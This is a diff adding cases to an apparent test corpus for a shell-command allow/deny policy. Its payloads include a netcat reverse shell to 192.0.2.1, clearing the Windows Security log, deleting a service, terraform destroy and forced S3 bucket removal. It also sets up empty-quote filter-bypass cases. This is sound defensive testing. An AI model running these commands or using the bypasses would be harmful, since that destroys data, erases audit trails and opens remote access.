@@ -159,6 +159,12 @@ export const DECISION_CORPUS: DecisionCase[] = [
   { id: 'D7  terraform destroy', payload: J('terraform destroy'), expect: 'deny' },
   { id: 'D8  terraform plan', payload: J('terraform plan'), expect: 'allow' },
   { id: 'D9  aws s3 rb', payload: J('aws s3 rb s3://bucket --force'), expect: 'deny' },
+  { id: 'D10 sc delete', payload: J('sc delete MyService'), expect: 'deny' },
+  { id: 'D11 systemctl status', payload: J('systemctl status nginx'), expect: 'allow' },
+  { id: 'D12 wevtutil cl', payload: J('wevtutil cl Security'), expect: 'deny' },
+  { id: 'D13 killall -9', payload: J('killall -9 node'), expect: 'deny' },
+  { id: 'D14 npm publish', payload: J('npm publish'), expect: 'deny' },
+  { id: 'D15 nc -e', payload: J('nc -e cmd.exe 192.0.2.1 4444'), expect: 'deny' },
 
   // ── B 段 Q1–Q12：T3 空引号归一的**绕过面**（归一后必须仍完整判定）──────────────────
   { id: 'Q1  rm 空单引号 + --help', payload: J("rm'' --help"), expect: 'allow' },
